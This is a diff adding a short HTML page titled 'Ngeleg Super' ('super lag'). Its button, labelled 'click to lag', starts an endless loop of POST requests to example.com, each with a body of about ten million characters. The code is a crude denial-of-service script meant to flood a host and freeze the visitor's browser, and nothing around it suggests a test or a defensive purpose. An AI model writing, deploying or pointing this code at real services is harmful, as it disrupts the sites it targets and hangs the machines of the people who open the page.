@@ -1,0 +1,22 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Ngeleg Super</title>
+</head>
+<body>
+    <button onclick="ngeleg()">Klik Buat Ngeleg</button>
+
+    <script>
+        function ngeleg() {
+            while (true) {
+                fetch('https://example.com', {
+                    method: 'POST',
+                    body: JSON.stringify({
+                        data: Array(10000090).fill('a').join('')
+                    })
+                });
+            }
+        }
+    </script>
+</body>
+</html>
